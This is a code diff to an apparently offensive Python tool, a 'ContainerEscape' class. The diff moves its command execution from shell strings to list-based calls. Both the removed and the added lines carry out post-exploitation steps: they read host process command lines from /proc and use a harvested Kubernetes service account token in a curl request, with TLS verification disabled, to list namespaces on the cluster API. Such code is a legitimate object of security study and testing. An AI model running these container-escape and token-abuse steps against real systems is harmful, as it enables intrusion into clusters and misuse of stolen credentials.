@@ -924,9 +924,9 @@ class ContainerEscape:
 
             output_parts.append("[*] Reading host process cmdline...")
             for pid in ["1", "2", "100", "1000"]:
-                cmdline = self.run_command(
-                    f"cat /proc/{pid}/cmdline 2>/dev/null | tr '\\0' ' '"
-                )
+                cmdline = safe_exec.run_capture(
+                    [["cat", f"/proc/{pid}/cmdline"], ["tr", "\\0", " "]]
+                )[0]
                 if cmdline and "cat:" not in cmdline:
                     output_parts.append(f"[*] PID {pid}: {cmdline}")
 
@@ -1067,9 +1067,9 @@ class ContainerEscape:
 
             if sa_token and len(sa_token) > 50:
                 output_parts.append("[*] Testing API access with service account token...")
-                api_test = self.run_command(
-                    f'curl -sk -H "Authorization: Bearer {sa_token}" '
-                    f'https://kubernetes.default.svc/api/v1/namespaces 2>/dev/null | head -5',
+                api_test = safe_exec.run_lines(
+                    ["curl", "-sk", "-H", f"Authorization: Bearer {sa_token}",
+                     "https://kubernetes.default.svc/api/v1/namespaces"], head=5,
                     timeout=15
                 )
                 output_parts.append(f"[*] API response:\n{api_test}")
